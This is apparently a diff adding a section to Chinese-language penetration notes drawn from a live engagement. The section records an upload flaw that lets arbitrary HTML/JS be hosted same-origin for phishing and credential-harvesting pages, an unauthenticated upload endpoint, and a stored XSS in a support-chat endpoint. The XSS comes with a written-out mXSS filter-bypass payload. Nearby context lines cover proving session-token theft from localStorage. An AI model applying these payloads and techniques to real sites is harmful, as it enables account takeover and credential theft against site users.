@@ -143,3 +143,11 @@ GFW/出口白名单/无公网 TLS 时外部回连全死。把链路留在目标�
 证据三件: ①上传返回的 URL ②`GET` 该 URL 的 `Content-Type` 与 body 头
 ③后台 bundle 里 `localStorage.setItem("<key>_token"` 那一行。
 三者齐 = 链路成立。点击未到时状态写"待触发", 不要写"已获取会话"。
+
+## 上传白名单放 HTML/SVG + 静态目录公开读（2026-10 ceypto 实战）
+- `POST /api/uploadFile` 放行 `.jpg/.png/.svg/.html`（只断 `.jsp/.php`）→ 落 `/picture/...`
+- `GET /picture/common/...` 无 token 200 → **同源托管任意 HTML/JS**（钓鱼页、凭证收割页）
+- 无鉴权版本：`POST /api/public/uploadimg!execute.action`，落盘 `/picture/chat/<date>/<uuid>.原名`
+- 客服聊天存储 XSS：`POST /api/newOnlinechat!send.action` 用 mXSS 绕 HTML 过滤
+  `<math><mtext><table><mglyph><style><!--</style><img title="--><img src=1 onerror=...>">`
+- **先验证后台路由存在**：本例 `/miliao` chunk 全 404，XSS 无法触发 → 空欢喜
